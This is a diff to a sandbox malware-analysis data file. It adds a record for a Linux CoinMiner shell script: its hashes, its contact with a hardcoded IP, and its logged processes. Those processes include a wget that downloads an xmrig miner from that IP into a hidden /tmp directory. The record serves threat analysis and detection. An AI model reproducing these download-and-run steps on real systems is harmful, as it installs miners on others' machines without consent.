@@ -1,7 +1,114 @@
 {
-  "generated": "2027-01-01T10:40:12Z",
+  "generated": "2027-01-01T16:40:09Z",
   "source": "Public MalwareBazaar samples detonated in VISI's sealed sandbox (no internet; every connection answered inside the lab).",
   "samples": [
+    {
+      "sha256": "d2749901f30ab256a4120ad0613ac4b3c932b6ec38042ff45e5912f32283edfb",
+      "md5": "9cbb3b6080a23f828621343a12354f6c",
+      "sha1": "e5f04462e8162ead94a979c3141014704e0db8e5",
+      "file_type": "sh",
+      "size": 8296,
+      "os": "linux",
+      "guest": "Debian Linux",
+      "engine": "VISI Linux sandbox",
+      "date": "2027-01-01",
+      "runs": 1,
+      "family": "CoinMiner",
+      "verdict": "malicious",
+      "verdict_by": "MalwareBazaar",
+      "sandbox_verdict": "unknown",
+      "assessment": {
+        "result": "too_little",
+        "ran": true,
+        "why": "It ran, but showed too little to judge: harmless programs show these signs too.",
+        "reasons": [
+          "It contacted a public address written into it, with no name lookup"
+        ]
+      },
+      "malscore": null,
+      "attack": [],
+      "signatures": [],
+      "network": {
+        "ips": [
+          "178.132.198.200"
+        ],
+        "domains": [],
+        "urls": [],
+        "contacted": [
+          "178.132.198.200:443"
+        ],
+        "http": [],
+        "dns": [],
+        "indicators": [
+          {
+            "type": "ip",
+            "value": "178.132.198.200",
+            "sources": [
+              "network"
+            ],
+            "confidence": "medium",
+            "shared_service": false
+          }
+        ]
+      },
+      "files": {
+        "dropped": [],
+        "written": [
+          "/tmp/.cm.uhDwja/x.tgz"
+        ],
+        "deleted": []
+      },
+      "registry_written": [],
+      "mutexes": [],
+      "processes": [
+        "/bin/sh <sample>",
+        "id -u",
+        "cat /sys/fs/cgroup/memory.max",
+        "cat /sys/fs/cgroup/memory/memory.limit_in_bytes",
+        "awk /^MemTotal:/{print $2} /proc/meminfo",
+        "hostname",
+        "tr -cd A-Za-z0-9._-",
+        "cut -c1-40",
+        "mkdir -p /tmp/.sysmon",
+        "chmod 755 /tmp/.sysmon",
+        "mktemp -d /tmp/.cm.XXXXXX",
+        "wget -q --no-check-certificate -T 30 -O /tmp/.cm.uhDwja/x.tgz https://178.132.198.200/xmrig-x64.tar.gz",
+        "tar -xzf /tmp/.cm.uhDwja/x.tgz -C /tmp/.cm.uhDwja",
+        "gzip -d",
+        "find /tmp/.cm.uhDwja -type f -name xmrig",
+        "head -n1",
+        "tar -tzf /tmp/.cm.uhDwja/x.tgz",
+        "grep -E xmrig$"
+      ],
+      "totals": {
+        "processes": 18,
+        "written": 1,
+        "deleted": 0,
+        "registry_written": 0,
+        "mutexes": 0
+      },
+      "background": {
+        "written": {
+          "count": 1,
+          "list": [
+            "/run/udev/queue"
+          ]
+        },
+        "deleted": {
+          "count": 1,
+          "list": [
+            "/run/udev/queue"
+          ]
+        }
+      },
+      "cut": [],
+      "details": {
+        "ssdeep": "192:e6eZ680DR66RDzfzEixc5SGSJedJKYcQsX2PTL2Snrd:e6eZCx1GYenKLQsAxnrd",
+        "type": "POSIX shell script, ASCII text executable, with very long lines (510)"
+      },
+      "rules": [],
+      "bazaar_url": "https://bazaar.abuse.ch/sample/d2749901f30ab256a4120ad0613ac4b3c932b6ec38042ff45e5912f32283edfb/"
+    },
     {
       "sha256": "071ff332e77bc80d4e43660d73792af2e73e0442c66d74edfec3740b7691b299",
       "md5": "b0ae6ca69c37cde9cfac380e677f044e",
@@ -24779,6 +24886,11 @@
     "177.221.180.26": {
       "asn": 52673,
       "owner": "WI-MAX INTERNET LTDA",
+      "country": "BR"
+    },
+    "178.132.198.200": {
+      "asn": 213920,
+      "owner": "FONSECA ALVES TECNOLOGIA LTDA",
       "country": "BR"
     },
     "178.204.223.210": {
